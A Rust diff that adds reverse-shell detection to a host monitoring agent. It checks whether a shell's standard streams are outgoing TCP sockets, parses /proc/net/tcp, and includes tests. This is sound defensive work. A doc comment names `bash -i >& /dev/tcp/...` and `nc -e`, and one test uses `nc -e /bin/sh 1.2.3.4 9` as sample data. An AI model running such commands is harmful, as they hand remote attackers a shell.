@@ -4,7 +4,9 @@
 
 use crate::config::Config;
 use crate::util::basename;
-use std::collections::HashMap;
+use std::collections::{HashMap, HashSet};
+#[cfg(target_os = "linux")]
+use std::path::PathBuf;
 use tripvex_common::{Finding, ProcInfo, Severity};
 
 const SHELLS: &[&str] = &[
@@ -438,12 +440,14 @@ pub struct ProcMon {
     /// (pid, start) -> the program it was running when last looked at. A
     /// process can wait and then exec something else.
     seen: HashMap<(u32, u64), Option<Program>>,
+    /// Shells already reported for talking over a network connection.
+    socket_shells: HashSet<(u32, u64)>,
 }
 
 /// The program a process is running: the file itself (device, inode) and the
 /// process name. Not its path, which also changes when a package upgrade
 /// replaces the file under a running process.
-type Program = (u64, u64, String);
+pub(crate) type Program = (u64, u64, String);
 
 #[cfg(target_os = "linux")]
 fn program(p: &ProcInfo) -> Option<Program> {
@@ -497,30 +501,59 @@ fn program(_p: &ProcInfo) -> Option<Program> {
 }
 
 impl ProcMon {
-    /// Evaluate processes that appeared since the previous pass.
-    pub fn scan(&mut self, cfg: &Config, procs: &mut [ProcInfo]) -> Vec<Finding> {
-        self.scan_with(cfg, procs, program)
+    /// Evaluate processes that appeared since the previous pass, and those
+    /// the kernel reported starting in between (`captured`), which may
+    /// already have exited.
+    pub fn scan(
+        &mut self,
+        cfg: &Config,
+        procs: &mut [ProcInfo],
+        captured: Vec<Captured>,
+    ) -> Vec<Finding> {
+        #[allow(unused_mut)]
+        let mut out = self.scan_with(cfg, procs, &captured, program);
+        #[cfg(target_os = "linux")]
+        out.extend(self.socket_scan(cfg, procs, outbound_tcp_stdio));
+        out
     }
 
     fn scan_with(
         &mut self,
         cfg: &Config,
         procs: &mut [ProcInfo],
+        captured: &[Captured],
         program: impl Fn(&ProcInfo) -> Option<Program>,
     ) -> Vec<Finding> {
         let me = std::process::id();
         let mut out = Vec::new();
+        // Looked at when they started; the same program need not be again.
+        let mut started: HashMap<(u32, u64), Option<Program>> = HashMap::new();
+        for c in captured {
+            if c.p.pid == me || c.p.ppid == me || c.ancestors.iter().any(|a| a.pid == me) {
+                continue;
+            }
+            out.extend(evaluate_captured(c, cfg));
+            if let Some(remote) = &c.socket {
+                if self.socket_shells.insert((c.p.pid, c.p.start)) && !allowed(&c.p, cfg) {
+                    out.push(socket_shell(&c.p, remote));
+                }
+            }
+            started.insert((c.p.pid, c.p.start), c.program.clone());
+        }
         let mut now = HashMap::with_capacity(procs.len());
         let mut fresh = Vec::new();
         for (i, p) in procs.iter().enumerate() {
             let id = (p.pid, p.start);
             let new = program(p);
             let old = self.seen.get(&id);
-            let known = match (old, &new) {
+            let mut known = match (old, &new) {
                 (None, _) => false,
                 (Some(Some(o)), Some(n)) => o == n,
                 _ => true,
             };
+            if let Some(at_start) = started.get(&id) {
+                known = known || at_start.is_none() || at_start == &new || new.is_none();
+            }
             let keep = new.or_else(|| old.cloned().flatten());
             now.insert(id, keep);
             if !known && p.pid != me && p.ppid != me {
@@ -552,6 +585,342 @@ impl ProcMon {
         self.seen = now;
         out
     }
+
+    /// Every running shell whose input or output is a connection it made
+    /// out to another machine: `bash -i >& /dev/tcp/...`, `nc -e`, or a
+    /// script that hands a socket to `/bin/sh`. Checked on every pass, not
+    /// only for new processes: a shell can redirect itself (`exec`).
+    #[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+    fn socket_scan(
+        &mut self,
+        cfg: &Config,
+        procs: &[ProcInfo],
+        check: impl Fn(u32) -> Option<String>,
+    ) -> Vec<Finding> {
+        let me = std::process::id();
+        let mut out = Vec::new();
+        let alive: HashSet<(u32, u64)> = procs.iter().map(|p| (p.pid, p.start)).collect();
+        self.socket_shells.retain(|id| alive.contains(id));
+        let by_pid: HashMap<u32, &ProcInfo> = procs.iter().map(|p| (p.pid, p)).collect();
+        for p in procs {
+            let id = (p.pid, p.start);
+            if p.pid == me
+                || p.ppid == me
+                || !is_shell(&norm_name(&p.name))
+                || self.socket_shells.contains(&id)
+            {
+                continue;
+            }
+            if let Some(remote) = check(p.pid) {
+                self.socket_shells.insert(id);
+                // The shells a reverse shell starts (its profile, its
+                // commands) inherit the connection: one report, for the top.
+                let parent_too = by_pid.get(&p.ppid).is_some_and(|a| {
+                    is_shell(&norm_name(&a.name))
+                        && check(a.pid).as_deref() == Some(remote.as_str())
+                });
+                if !parent_too && !allowed(p, cfg) {
+                    out.push(socket_shell(p, &remote));
+                }
+            }
+        }
+        out
+    }
+}
+
+/// A shell on a connection, unless its parent is a shell on the same one
+/// (then that parent is the one to report).
+#[cfg(target_os = "linux")]
+fn top_socket_shell(p: &ProcInfo, ancestors: &[ProcInfo]) -> Option<String> {
+    if !is_shell(&norm_name(&p.name)) {
+        return None;
+    }
+    let remote = outbound_tcp_stdio(p.pid)?;
+    let parent_too = ancestors.first().is_some_and(|a| {
+        is_shell(&norm_name(&a.name))
+            && outbound_tcp_stdio(a.pid).as_deref() == Some(remote.as_str())
+    });
+    (!parent_too).then_some(remote)
+}
+
+/// A process the kernel reported starting, as it was at that moment.
+#[derive(Clone, Debug)]
+pub struct Captured {
+    pub p: ProcInfo,
+    /// Parent, grandparent, great-grandparent, as far as they were alive.
+    pub ancestors: Vec<ProcInfo>,
+    pub(crate) program: Option<Program>,
+    /// A shell started talking to this remote address over its stdio.
+    pub socket: Option<String>,
+}
+
+/// The process rules for a captured start.
+pub fn evaluate_captured(c: &Captured, cfg: &Config) -> Vec<Finding> {
+    let anc: Vec<&ProcInfo> = c.ancestors.iter().collect();
+    evaluate(&c.p, &anc, cfg)
+}
+
+/// Capture a process that has just started a new program. Done at once,
+/// from the event thread: a short-lived program is gone a moment later.
+#[cfg(target_os = "linux")]
+pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captured> {
+    // The program first: on a fast machine a short-lived one has exited, and
+    // its /proc entry lost the path, within a millisecond.
+    let exe = std::fs::read_link(format!("/proc/{}/exe", pid))
+        .map(|p| p.to_string_lossy().into_owned())
+        .ok();
+    // Gone already: what is known of it is filled in from the file it
+    // executed (kevents, fanotify) before it is judged.
+    let mut p = read_proc(pid, users).unwrap_or(ProcInfo {
+        pid,
+        ..Default::default()
+    });
+    if p.exe.is_empty() {
+        p.exe = exe
+            .or_else(|| super::kevents::exec_path(pid))
+            .unwrap_or_default();
+    }
+    if p.ppid == me {
+        return None;
+    }
+    let mut ancestors = Vec::new();
+    let mut cur = p.ppid;
+    for _ in 0..3 {
+        if cur == 0 || cur == pid {
+            break;
+        }
+        let Some(a) = read_proc(cur, users) else {
+            break;
+        };
+        cur = a.ppid;
+        ancestors.push(a);
+    }
+    let socket = top_socket_shell(&p, &ancestors);
+    Some(Captured {
+        program: program(&p),
+        p,
+        ancestors,
+        socket,
+    })
+}
+
+/// Capture a process as the kernel opens a program file for it to run
+/// (fanotify). At this moment /proc still shows the program it is leaving,
+/// so the name and path come from the file; the parent, user and start
+/// time do not change with exec.
+#[cfg(target_os = "linux")]
+pub fn capture_opened(
+    pid: u32,
+    path: &str,
+    users: &HashMap<u32, String>,
+    me: u32,
+) -> Option<Captured> {
+    let before = read_proc(pid, users);
+    if pid == me || before.as_ref().is_some_and(|b| b.ppid == me) {
+        return None;
+    }
+    let (ppid, start, user) = before
+        .map(|b| (b.ppid, b.start, b.user))
+        .unwrap_or_default();
+    let p = ProcInfo {
+        pid,
+        ppid,
+        name: basename(path).chars().take(15).collect(),
+        exe: path.to_string(),
+        cmdline: String::new(),
+        user,
+        start,
+    };
+    let mut ancestors = Vec::new();
+    let mut cur = ppid;
+    for _ in 0..3 {
+        if cur == 0 || cur == pid {
+            break;
+        }
+        let Some(a) = read_proc(cur, users) else {
+            break;
+        };
+        cur = a.ppid;
+        ancestors.push(a);
+    }
+    // The descriptors are already in place when exec opens the program.
+    let socket = top_socket_shell(&p, &ancestors);
+    Some(Captured {
+        program: None,
+        p,
+        ancestors,
+        socket,
+    })
+}
+
+fn allowed(p: &ProcInfo, cfg: &Config) -> bool {
+    let name = norm_name(&p.name);
+    cfg.allow.process_names.iter().any(|n| norm_name(n) == name)
+        || (!p.exe.is_empty()
+            && cfg
+                .allow
+                .process_paths
+                .iter()
+                .any(|pre| p.exe.starts_with(pre.as_str())))
+}
+
+fn socket_shell(p: &ProcInfo, remote: &str) -> Finding {
+    base(
+        "proc.socket_shell",
+        Severity::Critical,
+        format!("Shell connected to {}: {} (pid {})", remote, p.name, p.pid),
+        p,
+    )
+    .detail(format!(
+        "The shell '{}' reads its commands from, or writes its output to, a network connection it opened to {}. That is a reverse shell: someone on that machine is typing commands here. Unlike a command-line match, this holds however the shell was started.",
+        p.name, remote
+    ))
+    .ev("remote", remote)
+}
+
+/// One row of `/proc/net/tcp` or `tcp6`.
+#[derive(Debug, PartialEq)]
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+struct TcpRow {
+    local: (std::net::IpAddr, u16),
+    remote: (std::net::IpAddr, u16),
+    state: u8,
+    inode: u64,
+}
+
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn hex_addr(s: &str) -> Option<(std::net::IpAddr, u16)> {
+    let (a, p) = s.split_once(':')?;
+    let port = u16::from_str_radix(p, 16).ok()?;
+    // The kernel prints each 32-bit word in host byte order.
+    let word = |i: usize| -> Option<[u8; 4]> {
+        Some(
+            u32::from_str_radix(a.get(i * 8..i * 8 + 8)?, 16)
+                .ok()?
+                .to_ne_bytes(),
+        )
+    };
+    let ip = match a.len() {
+        8 => std::net::IpAddr::from(word(0)?),
+        32 => {
+            let mut b = [0u8; 16];
+            for i in 0..4 {
+                b[i * 4..i * 4 + 4].copy_from_slice(&word(i)?);
+            }
+            std::net::IpAddr::from(b)
+        }
+        _ => return None,
+    };
+    Some((ip, port))
+}
+
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn parse_tcp_table(text: &str) -> Vec<TcpRow> {
+    text.lines()
+        .skip(1)
+        .filter_map(|l| {
+            let f: Vec<&str> = l.split_whitespace().collect();
+            Some(TcpRow {
+                local: hex_addr(f.get(1)?)?,
+                remote: hex_addr(f.get(2)?)?,
+                state: u8::from_str_radix(f.get(3)?, 16).ok()?,
+                inode: f.get(9)?.parse().ok()?,
+            })
+        })
+        .collect()
+}
+
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn loopback(ip: &std::net::IpAddr) -> bool {
+    match ip {
+        std::net::IpAddr::V4(v) => v.is_loopback(),
+        std::net::IpAddr::V6(v) => {
+            v.is_loopback() || v.to_ipv4_mapped().is_some_and(|m| m.is_loopback())
+        }
+    }
+}
+
+/// The remote end of an outgoing connection among these sockets: not one
+/// accepted on a port this host listens on (inetd and socket-activated
+/// services hand those to their programs), and not to this host itself.
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn outbound_remote(rows: &[TcpRow], inodes: &HashSet<u64>) -> Option<String> {
+    const LISTEN: u8 = 0x0A;
+    let listening: HashSet<u16> = rows
+        .iter()
+        .filter(|r| r.state == LISTEN)
+        .map(|r| r.local.1)
+        .collect();
+    rows.iter()
+        .filter(|r| r.inode != 0 && inodes.contains(&r.inode) && r.state != LISTEN)
+        .filter(|r| r.remote.1 != 0 && !loopback(&r.remote.0))
+        .find(|r| !listening.contains(&r.local.1))
+        .map(|r| {
+            let ip = match r.remote.0 {
+                std::net::IpAddr::V6(v) => v
+                    .to_ipv4_mapped()
+                    .map(std::net::IpAddr::V4)
+                    .unwrap_or(r.remote.0),
+                v4 => v4,
+            };
+            std::net::SocketAddr::new(ip, r.remote.1).to_string()
+        })
+}
+
+/// If stdin, stdout or stderr of the process is an outgoing TCP connection,
+/// its remote address. Seen in the process's own network namespace, so a
+/// shell in a container is judged by the container's connections.
+#[cfg(target_os = "linux")]
+pub fn outbound_tcp_stdio(pid: u32) -> Option<String> {
+    let mut inodes = HashSet::new();
+    for fd in 0..3 {
+        if let Ok(l) = std::fs::read_link(format!("/proc/{}/fd/{}", pid, fd)) {
+            let l = l.to_string_lossy();
+            if let Some(i) = l
+                .strip_prefix("socket:[")
+                .and_then(|r| r.strip_suffix(']'))
+                .and_then(|i| i.parse::<u64>().ok())
+            {
+                inodes.insert(i);
+            }
+        }
+    }
+    if inodes.is_empty() {
+        return None;
+    }
+    let mut rows = Vec::new();
+    for t in ["tcp", "tcp6"] {
+        // Per network namespace since 2.6.25; the host's table before.
+        let text = crate::util::read_lossy(format!("/proc/{}/net/{}", pid, t))
+            .or_else(|| crate::util::read_lossy(format!("/proc/net/{}", t)));
+        if let Some(text) = text {
+            rows.extend(parse_tcp_table(&text));
+        }
+    }
+    outbound_remote(&rows, &inodes)
+}
+
+/// A process that has this file open right now, if any.
+#[cfg(target_os = "linux")]
+pub fn holder_of(path: &std::path::Path) -> Option<u32> {
+    let me = std::process::id();
+    for e in std::fs::read_dir("/proc").ok()?.flatten() {
+        let Some(pid) = e.file_name().to_str().and_then(|s| s.parse::<u32>().ok()) else {
+            continue;
+        };
+        if pid == me {
+            continue;
+        }
+        let Ok(fds) = std::fs::read_dir(e.path().join("fd")) else {
+            continue;
+        };
+        for fd in fds.flatten().take(4096) {
+            if std::fs::read_link(fd.path()).is_ok_and(|l| l == path) {
+                return Some(pid);
+            }
+        }
+    }
+    None
 }
 
 /// On Windows the process snapshot has no command line; fetch it for the
@@ -598,67 +967,77 @@ fn fill_cmdline(_p: &mut ProcInfo) {}
 
 #[cfg(target_os = "linux")]
 pub fn list() -> Vec<ProcInfo> {
-    use std::os::unix::fs::MetadataExt;
     let users = crate::detect::accounts::uid_names();
     let mut out = Vec::new();
     let Ok(rd) = std::fs::read_dir("/proc") else {
         return out;
     };
-    let own_ns = std::fs::read_link("/proc/self/ns/pid").ok();
-    let own_user_ns = std::fs::read_link("/proc/self/ns/user").ok();
     for e in rd.flatten() {
         let fname = e.file_name();
         let Some(pid) = fname.to_str().and_then(|s| s.parse::<u32>().ok()) else {
             continue;
         };
-        let dir = e.path();
-        let Some(stat) = crate::util::read_lossy(dir.join("stat")) else {
-            continue;
-        };
-        let Some((name, ppid, start)) = parse_stat(&stat) else {
-            continue;
-        };
-        // Capped: a process can make its own command line gigabytes long.
-        let cmdline = crate::util::read_capped(dir.join("cmdline"), 16_384)
-            .map(|b| {
-                let s: String = String::from_utf8_lossy(&b)
-                    .chars()
-                    .map(|c| if c == '\0' { ' ' } else { c })
-                    .collect();
-                crate::util::clip(s.trim(), 4096)
-            })
-            .unwrap_or_default();
-        let exe = std::fs::read_link(dir.join("exe"))
-            .map(|p| p.to_string_lossy().to_string())
-            .unwrap_or_default();
-        let user = std::fs::metadata(&dir)
-            .map(|m| {
-                // A container's uids are not this host's accounts: naming
-                // one would lock an unrelated host account.
-                let ns = std::fs::read_link(dir.join("ns/pid")).ok();
-                // With a user namespace of its own (rootless, unshare) the
-                // uid seen here is the real host account.
-                let uns = std::fs::read_link(dir.join("ns/user")).ok();
-                if ns.is_some() && own_ns.is_some() && ns != own_ns && uns == own_user_ns {
-                    return format!("container-uid:{}", m.uid());
-                }
-                users
-                    .get(&m.uid())
-                    .cloned()
-                    .unwrap_or_else(|| m.uid().to_string())
-            })
-            .unwrap_or_default();
-        out.push(ProcInfo {
-            pid,
-            ppid,
-            name,
-            exe,
-            cmdline,
-            user,
-            start,
-        });
+        if let Some(p) = read_proc(pid, &users) {
+            out.push(p);
+        }
     }
     out
+}
+
+/// One process from `/proc/<pid>`, or None once it has gone.
+#[cfg(target_os = "linux")]
+pub fn read_proc(pid: u32, users: &HashMap<u32, String>) -> Option<ProcInfo> {
+    use std::os::unix::fs::MetadataExt;
+    static OWN_NS: std::sync::OnceLock<(Option<PathBuf>, Option<PathBuf>)> =
+        std::sync::OnceLock::new();
+    let (own_ns, own_user_ns) = OWN_NS.get_or_init(|| {
+        (
+            std::fs::read_link("/proc/self/ns/pid").ok(),
+            std::fs::read_link("/proc/self/ns/user").ok(),
+        )
+    });
+    let dir = PathBuf::from(format!("/proc/{}", pid));
+    let stat = crate::util::read_lossy(dir.join("stat"))?;
+    let (name, ppid, start) = parse_stat(&stat)?;
+    // Capped: a process can make its own command line gigabytes long.
+    let cmdline = crate::util::read_capped(dir.join("cmdline"), 16_384)
+        .map(|b| {
+            let s: String = String::from_utf8_lossy(&b)
+                .chars()
+                .map(|c| if c == '\0' { ' ' } else { c })
+                .collect();
+            crate::util::clip(s.trim(), 4096)
+        })
+        .unwrap_or_default();
+    let exe = std::fs::read_link(dir.join("exe"))
+        .map(|p| p.to_string_lossy().to_string())
+        .unwrap_or_default();
+    let user = std::fs::metadata(&dir)
+        .map(|m| {
+            // A container's uids are not this host's accounts: naming
+            // one would lock an unrelated host account.
+            let ns = std::fs::read_link(dir.join("ns/pid")).ok();
+            // With a user namespace of its own (rootless, unshare) the
+            // uid seen here is the real host account.
+            let uns = std::fs::read_link(dir.join("ns/user")).ok();
+            if ns.is_some() && own_ns.is_some() && ns != *own_ns && uns == *own_user_ns {
+                return format!("container-uid:{}", m.uid());
+            }
+            users
+                .get(&m.uid())
+                .cloned()
+                .unwrap_or_else(|| m.uid().to_string())
+        })
+        .unwrap_or_default();
+    Some(ProcInfo {
+        pid,
+        ppid,
+        name,
+        exe,
+        cmdline,
+        user,
+        start,
+    })
 }
 
 /// Parse `/proc/<pid>/stat` into (comm, ppid, starttime).
@@ -805,18 +1184,18 @@ mod tests {
         let child = p(11, 10, "nginx", "/usr/sbin/nginx", "nginx: worker");
         let nginx = |_: &ProcInfo| Some((1, 100, "nginx".to_string()));
         assert!(m
-            .scan_with(&cfg, &mut [web.clone(), child], nginx)
+            .scan_with(&cfg, &mut [web.clone(), child], &[], nginx)
             .is_empty());
         let sh = |p: &ProcInfo| match p.pid {
             11 => Some((1, 200, "sh".to_string())),
             _ => Some((1, 100, "nginx".to_string())),
         };
         let execd = p(11, 10, "sh", "/bin/dash", "sh -c id");
-        let f = m.scan_with(&cfg, &mut [web.clone(), execd.clone()], sh);
+        let f = m.scan_with(&cfg, &mut [web.clone(), execd.clone()], &[], sh);
         assert!(rules(&f).contains(&"proc.service_shell"), "{:?}", f);
         let quiet = |m: &mut ProcMon, q: ProcInfo, gone: bool| {
             let id = |p: &ProcInfo| if gone { None } else { sh(p) };
-            let f = m.scan_with(&cfg, &mut [web.clone(), q], id);
+            let f = m.scan_with(&cfg, &mut [web.clone(), q], &[], id);
             assert!(f.is_empty(), "{:?}", f);
         };
         quiet(&mut m, execd.clone(), false);
@@ -831,7 +1210,7 @@ mod tests {
         // Unreadable for one pass, then something else: still noticed.
         quiet(&mut m, execd.clone(), true);
         let other = |p: &ProcInfo| Some((1, p.pid as u64 + 900, norm_name(&p.name)));
-        let f = m.scan_with(&cfg, &mut [web.clone(), execd], other);
+        let f = m.scan_with(&cfg, &mut [web.clone(), execd], &[], other);
         assert!(rules(&f).contains(&"proc.service_shell"), "{:?}", f);
     }
 
@@ -1031,9 +1410,9 @@ mod tests {
         let cfg = Config::default();
         let mut mon = ProcMon::default();
         let mut procs = vec![p(100, 1, "nc", "/usr/bin/nc", "nc -e /bin/sh 1.2.3.4 9")];
-        assert_eq!(mon.scan(&cfg, &mut procs).len(), 1);
+        assert_eq!(mon.scan(&cfg, &mut procs, Vec::new()).len(), 1);
         assert!(
-            mon.scan(&cfg, &mut procs).is_empty(),
+            mon.scan(&cfg, &mut procs, Vec::new()).is_empty(),
             "already-seen process is not re-evaluated"
         );
     }
@@ -1578,20 +1957,20 @@ mod tests {
             p(me, 1, "tripvex-agent", "/usr/bin/tripvex-agent", ""),
             bad(500, me),
         ];
-        assert!(mon.scan(&cfg, &mut procs).is_empty());
+        assert!(mon.scan(&cfg, &mut procs, Vec::new()).is_empty());
         // A reverse shell whose ancestry runs through the agent is skipped too.
         let mut procs = vec![
             p(me, 1, "tripvex-agent", "/usr/bin/tripvex-agent", ""),
             p(600, me, "sh", "/bin/sh", "sh"),
             bad(601, 600),
         ];
-        assert!(mon.scan(&cfg, &mut procs).is_empty());
+        assert!(mon.scan(&cfg, &mut procs, Vec::new()).is_empty());
         // Same pid with a new start time is a new process.
         let mut procs = vec![bad(700, 1)];
-        assert_eq!(mon.scan(&cfg, &mut procs).len(), 1);
+        assert_eq!(mon.scan(&cfg, &mut procs, Vec::new()).len(), 1);
         procs[0].start = 2;
-        assert_eq!(mon.scan(&cfg, &mut procs).len(), 1);
-        assert!(mon.scan(&cfg, &mut procs).is_empty());
+        assert_eq!(mon.scan(&cfg, &mut procs, Vec::new()).len(), 1);
+        assert!(mon.scan(&cfg, &mut procs, Vec::new()).is_empty());
     }
 
     #[test]
@@ -1603,11 +1982,167 @@ mod tests {
             named(50, 1, "apache2", "/usr/sbin/apache2 -k start"),
             named(60, 50, "sh", "sh -c whoami"),
         ];
-        let f = mon.scan(&cfg, &mut procs);
+        let f = mon.scan(&cfg, &mut procs, Vec::new());
         assert_eq!(rules(&f), vec!["proc.service_shell"]);
         assert_eq!(f[0].evidence["service"], "apache2");
         // A process that is its own parent does not loop forever.
         let mut procs = vec![named(70, 70, "sh", "sh")];
-        assert!(mon.scan(&cfg, &mut procs).is_empty());
+        assert!(mon.scan(&cfg, &mut procs, Vec::new()).is_empty());
+    }
+}
+
+#[cfg(test)]
+mod socket_tests {
+    use super::*;
+
+    fn proc(pid: u32, ppid: u32, name: &str, cmd: &str) -> ProcInfo {
+        ProcInfo {
+            pid,
+            ppid,
+            name: name.into(),
+            exe: format!("/usr/bin/{}", name),
+            cmdline: cmd.into(),
+            user: "www-data".into(),
+            start: pid as u64 * 10,
+        }
+    }
+
+    /// /proc/net/tcp as a little-endian host prints it.
+    const TCP: &str = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode
+   0: 00000000:0016 00000000:0000 0A 00000000:00000000 00:00000000 00000000     0        0 1111 1 0000000000000000 100 0 0 10 0
+   1: 0A00020F:0016 0202000A:D431 01 00000000:00000000 02:000A7F8B 00000000     0        0 2222 4 0000000000000000 20 4 29 10 -1
+   2: 0A00020F:A2C4 1400340A:115C 01 00000000:00000000 00:00000000 00000000    33        0 3333 1 0000000000000000 20 4 30 10 -1
+   3: 0100007F:B5E2 0100007F:1F90 01 00000000:00000000 00:00000000 00000000    33        0 4444 1 0000000000000000 20 4 30 10 -1
+";
+    const TCP6: &str = "  sl  local_address                         remote_address                        st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode
+   0: 0000000000000000FFFF00000F02000A:9C40 0000000000000000FFFF0000C6336410:01BB 01 00000000:00000000 00:00000000 00000000    33        0 5555 1 0000000000000000 20 4 30 10 -1
+";
+
+    fn rows() -> Vec<TcpRow> {
+        let mut r = parse_tcp_table(TCP);
+        r.extend(parse_tcp_table(TCP6));
+        r
+    }
+
+    #[test]
+    fn tcp_tables_parse_in_host_order() {
+        let r = rows();
+        assert_eq!(r.len(), 5);
+        if cfg!(target_endian = "little") {
+            assert_eq!(r[2].remote, ("10.52.0.20".parse().unwrap(), 4444));
+            assert_eq!(r[2].local.1, 0xA2C4);
+            assert_eq!(r[4].remote.0.to_string(), "::ffff:16.100.51.198");
+        }
+        assert_eq!(r[0].state, 0x0A);
+        assert_eq!(r[3].inode, 4444);
+    }
+
+    #[test]
+    fn only_outgoing_connections_to_other_hosts_count() {
+        if cfg!(target_endian = "big") {
+            return;
+        }
+        let r = rows();
+        let one = |i: u64| HashSet::from([i]);
+        assert_eq!(
+            outbound_remote(&r, &one(3333)).as_deref(),
+            Some("10.52.0.20:4444")
+        );
+        assert_eq!(
+            outbound_remote(&r, &one(5555)).as_deref(),
+            Some("16.100.51.198:443")
+        );
+        // Accepted on port 22, where this host listens: inetd, sshd -i.
+        assert_eq!(outbound_remote(&r, &one(2222)), None);
+        // To this host itself: a local health check.
+        assert_eq!(outbound_remote(&r, &one(4444)), None);
+        assert_eq!(outbound_remote(&r, &one(1111)), None, "a listening socket");
+        assert_eq!(outbound_remote(&r, &one(9999)), None, "a unix socket");
+    }
+
+    #[test]
+    fn shells_on_a_connection_are_reported_once_and_only_shells() {
+        let cfg = Config::default();
+        let mut mon = ProcMon::default();
+        let procs = vec![
+            proc(200, 1, "bash", "bash -i"),
+            proc(201, 1, "curl", "curl https://example.com"),
+            proc(202, 1, "sh", "sh"),
+        ];
+        let check = |pid: u32| (pid != 202).then(|| "203.0.113.9:4444".to_string());
+        let f = mon.socket_scan(&cfg, &procs, check);
+        assert_eq!(f.len(), 1, "{:?}", f);
+        assert_eq!(f[0].rule, "proc.socket_shell");
+        assert_eq!(f[0].severity, Severity::Critical);
+        assert_eq!(
+            f[0].evidence.get("remote").map(|s| s.as_str()),
+            Some("203.0.113.9:4444")
+        );
+        assert!(
+            mon.socket_scan(&cfg, &procs, check).is_empty(),
+            "once per process"
+        );
+        // The same pid with a new start time is a new process.
+        let again = vec![ProcInfo {
+            start: 1,
+            ..procs[0].clone()
+        }];
+        assert_eq!(mon.socket_scan(&cfg, &again, check).len(), 1);
+        // Shells started by the reverse shell share its connection.
+        let mut mon = ProcMon::default();
+        let chain = vec![
+            proc(210, 1, "bash", "bash -i"),
+            proc(211, 210, "dash", "/bin/sh /usr/bin/lesspipe"),
+            proc(212, 211, "bash", "bash -c x"),
+        ];
+        let all = |_: u32| Some("203.0.113.9:4444".to_string());
+        let f = mon.socket_scan(&cfg, &chain, all);
+        assert_eq!(f.len(), 1, "{:?}", f);
+        assert_eq!(f[0].evidence.get("pid").map(|s| s.as_str()), Some("210"));
+        let mut allow = Config::default();
+        allow.allow.process_names = vec!["bash".into()];
+        let mut mon = ProcMon::default();
+        assert!(mon.socket_scan(&allow, &procs, check).is_empty());
+    }
+
+    /// A process the kernel reported, gone by the time of the pass: still
+    /// judged, with the ancestors it had when it started.
+    #[test]
+    fn captured_starts_are_judged_even_after_they_exit() {
+        let cfg = Config::default();
+        let mut mon = ProcMon::default();
+        let php = ProcInfo {
+            exe: "/usr/sbin/php-fpm8.2".into(),
+            ..proc(300, 1, "php-fpm8.2", "php-fpm: pool www")
+        };
+        let sh = proc(301, 300, "sh", "sh -c id");
+        let c = Captured {
+            p: sh.clone(),
+            ancestors: vec![php.clone()],
+            program: Some((1, 2, "sh".into())),
+            socket: None,
+        };
+        let f = mon.scan_with(&cfg, &mut [php.clone()], std::slice::from_ref(&c), |_| None);
+        assert!(f.iter().any(|f| f.rule == "proc.service_shell"), "{:?}", f);
+        // Still running at the pass: not judged a second time.
+        let mut mon = ProcMon::default();
+        let prog = |p: &ProcInfo| Some((1, 2, norm_name(&p.name)));
+        let f = mon.scan_with(
+            &cfg,
+            &mut [php.clone(), sh.clone()],
+            std::slice::from_ref(&c),
+            prog,
+        );
+        assert_eq!(
+            f.iter().filter(|f| f.rule == "proc.service_shell").count(),
+            1
+        );
+        let with_socket = Captured {
+            socket: Some("198.51.100.7:9001".into()),
+            ..c
+        };
+        let mut mon = ProcMon::default();
+        let f = mon.scan_with(&cfg, &mut [], &[with_socket], |_| None);
+        assert!(f.iter().any(|f| f.rule == "proc.socket_shell"));
     }
 }
